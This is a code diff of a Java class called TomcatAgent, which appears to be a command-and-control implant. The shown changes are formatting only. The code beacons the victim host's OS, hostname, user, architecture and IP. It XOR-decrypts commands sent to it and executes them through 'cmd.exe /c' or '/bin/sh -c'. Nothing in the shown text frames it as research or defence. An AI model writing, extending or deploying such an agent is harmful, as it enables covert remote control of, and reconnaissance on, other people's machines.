@@ -56,15 +56,7 @@ public class TomcatAgent {
         String arch = System.getProperty("os.arch");
         String agentIP = getLocalIP();
 
-        String info = String.format(
-            "{\"os\":\"%s\",\"hostname\":\"%s\",\"user\":\"%s\",\"architecture\":\"%s\",\"agentIP\":\"%s\",\"pythonVersion\":\"Java-%s\"}",
-            os,
-            hostname,
-            user,
-            arch,
-            agentIP,
-            System.getProperty("java.version")
-        );
+        String info = String.format("{\"os\":\"%s\",\"hostname\":\"%s\",\"user\":\"%s\",\"architecture\":\"%s\",\"agentIP\":\"%s\",\"pythonVersion\":\"Java-%s\"}", os, hostname, user, arch, agentIP, System.getProperty("java.version"));
 
         out.write(info.getBytes());
         out.flush();
@@ -83,9 +75,7 @@ public class TomcatAgent {
                 try {
                     String command = decrypt(cmdBuffer.toByteArray());
                     if (command != null && !command.isEmpty()) {
-                        System.out.println(
-                            "[+] Command: " + command.substring(0, Math.min(50, command.length())) + "..."
-                        );
+                        System.out.println("[+] Command: " + command.substring(0, Math.min(50, command.length())) + "...");
 
                         String output = executeCommand(command, hostname, user, os, arch, agentIP);
 
@@ -135,14 +125,7 @@ public class TomcatAgent {
         }
     }
 
-    private static String executeCommand(
-        String command,
-        String hostname,
-        String user,
-        String os,
-        String arch,
-        String agentIP
-    ) {
+    private static String executeCommand(String command, String hostname, String user, String os, String arch, String agentIP) {
         try {
             if (command.equals("SYSINFO")) {
                 StringBuilder info = new StringBuilder();
@@ -162,9 +145,9 @@ public class TomcatAgent {
 
             String[] cmd;
             if (os.toLowerCase().contains("win")) {
-                cmd = new String[] { "cmd.exe", "/c", command };
+                cmd = new String[] {"cmd.exe", "/c", command};
             } else {
-                cmd = new String[] { "/bin/sh", "-c", command };
+                cmd = new String[] {"/bin/sh", "-c", command};
             }
 
             Process process = Runtime.getRuntime().exec(cmd);
@@ -222,7 +205,7 @@ public class TomcatAgent {
     private static byte[] xorEncrypt(byte[] data, byte[] key) {
         byte[] output = new byte[data.length];
         for (int i = 0; i < data.length; i++) {
-            output[i] = (byte) (data[i] ^ key[i % key.length]);
+            output[i] = (byte)(data[i] ^ key[i % key.length]);
         }
         return output;
     }
